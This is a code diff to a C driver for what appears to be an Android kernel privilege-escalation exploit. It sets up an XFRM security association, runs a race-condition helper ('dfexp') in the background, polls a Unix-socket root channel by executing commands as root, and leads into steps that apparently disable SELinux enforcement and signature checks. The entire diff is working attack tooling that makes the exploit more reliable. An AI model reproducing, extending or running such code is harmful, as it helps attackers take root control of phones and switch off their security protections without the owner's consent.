@@ -28,7 +28,12 @@
 #include "xfrm_sa.h"
 #include "embed.h"
 
-#define WORKDIR "/data/local/tmp/dco-exploit"
+/* Extract/operate next to the binary that was actually staged. The app stages
+ * to /data/local/tmp/ghostlock-dco; a hardcoded /data/local/tmp/dco-exploit can
+ * be owned by a stale u0_a231 dir and is unreachable from the shell domain.
+ * WORKDIR="." plus a chdir() to /proc/self/exe's dirname in main() keeps every
+ * "cd %s" / WORKDIR "/file" below working unchanged and path-independent. */
+#define WORKDIR "."
 
 static int g_permissive = 0, g_sigoff = 0, g_full = 0, g_bakasu = 0;
 
@@ -226,10 +231,35 @@ static int run_dirtyfrag(void)
     }
     fprintf(stderr, "[+] XFRM SA ready via IpsecBridge: %s", params);
 
+    /* dfexp triggers the init-domain hook, but this build never creates the
+     * /dev/dfk marker it then waits for: @dfks is already live while dfexp
+     * still spins up to 180s. Run it in the background and poll the channel
+     * directly, then stop it as soon as root answers. Killing dfexp matters:
+     * otherwise its 4096 collision threads overlap the sigoff scan below. */
     snprintf(cmd, sizeof(cmd),
-        "cd %s && timeout 220 ./dfexp %s 2>&1 | tee .log_df",
+        "cd %s && (nohup timeout 220 ./dfexp %s 2>&1 | tee .log_df &) ",
         WORKDIR, params);
-    rc = run_sh(cmd);
+    run_sh(cmd);
+
+    rc = -1;
+    for (waits = 0; waits < 180; waits++) {
+        if (run_sh("grep -q @dfks /proc/net/unix 2>/dev/null") == 0 &&
+            run_sh("cd " WORKDIR " && timeout 3 ./kgsh4 0 /system/bin/id "
+                   ">/dev/null 2>&1") == 0) {
+            fprintf(stderr,
+                "[+] @dfks root channel live after %ds (early exit)\n", waits);
+            rc = 0;
+            break;
+        }
+        usleep(1000000);
+    }
+    if (rc != 0) {
+        fprintf(stderr, "[-] @dfks never came up in 180s; see .log_df\n");
+        run_sh("tail -20 " WORKDIR "/.log_df 2>&1");
+    }
+    /* The init-domain server owns @dfks and survives dfexp's exit (verified:
+     * magiskd came up after a dfexp timeout). Stop it before sigoff starts. */
+    run_sh("pkill -f '[d]fexp' 2>/dev/null");
 
     /* Release the Java helper so it can close the SA. */
     run_sh("touch " WORKDIR "/.ipsec_done");
@@ -358,6 +388,23 @@ static int run_bakasu_ko(void)
 int main(int argc, char **argv)
 {
     int rc;
+    char exe[4096];
+    ssize_t n;
+    char *slash;
+
+    /* cd to the directory holding this ELF so WORKDIR (".") resolves to the
+     * staged copy's own folder, never a stale/hijacked path. */
+    n = readlink("/proc/self/exe", exe, sizeof(exe) - 1);
+    if (n > 0) {
+        exe[n] = 0;
+        slash = strrchr(exe, '/');
+        if (slash && slash != exe) {
+            *slash = 0;
+            if (chdir(exe) != 0)
+                fprintf(stderr, "[!] chdir(%s) failed: %s\n", exe, strerror(errno));
+        }
+    }
+    fprintf(stderr, "[*] workdir=%s\n", getcwd(exe, sizeof(exe)) ? exe : "?");
 
     if (parse_args(argc, argv) < 0) return 2;
     banner();
